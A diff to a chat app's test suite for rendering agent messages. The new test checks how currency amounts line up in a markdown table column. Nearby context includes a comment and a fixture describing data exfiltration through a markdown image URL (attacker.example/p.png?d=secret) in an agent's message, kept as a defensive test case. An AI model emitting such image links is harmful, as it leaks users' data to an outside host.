@@ -1394,6 +1394,32 @@ describe("message images", () => {
   // `![](…?d=<data>)` in an agent's message would leak data if the chat fetched it on open.
   const image = { href: "https://attacker.example/p.png?d=secret", alt: "status", title: null };
 
+  it("lines up one currency's amounts in a column of an agent's table, and touches nothing else", () => {
+    const table = (rows: ReadonlyArray<string>) =>
+      ["| Client | Owed | Paid |", "|---|---:|---:|", ...rows].join("\n");
+    expect(
+      kinBodyMarkdown(
+        table([
+          "| A | $24,178 | ¥1,200 |",
+          "| B | $5,309.95 | ¥95 |",
+          "| C | €40 | KWD 3 |",
+          "| **All** | **$29,487** | KWD 5.250 |",
+          "| D | about $3 | $7 |",
+        ]),
+      ),
+    ).toBe(
+      table([
+        "| A | $24,178.00 | ¥1,200 |",
+        "| B | $5,309.95 | ¥95 |",
+        "| C | €40 | KWD 3.000 |",
+        "| **All** | **$29,487.00** | KWD 5.250 |",
+        "| D | about $3 | $7 |",
+      ]),
+    );
+    const code = "```\n" + table(["| A | $1 | |", "| B | $1.50 | |"]) + "\n```";
+    expect(kinBodyMarkdown(code)).toBe(code);
+  });
+
   it("writes a day an agent copied from its data as the reader writes one, never inside code or a name", () => {
     expect(
       kinDatesAsRead("| Signed | 2023-12-27 |\n| Met | 2023-12-27T15:46 |", "en-US").replace(
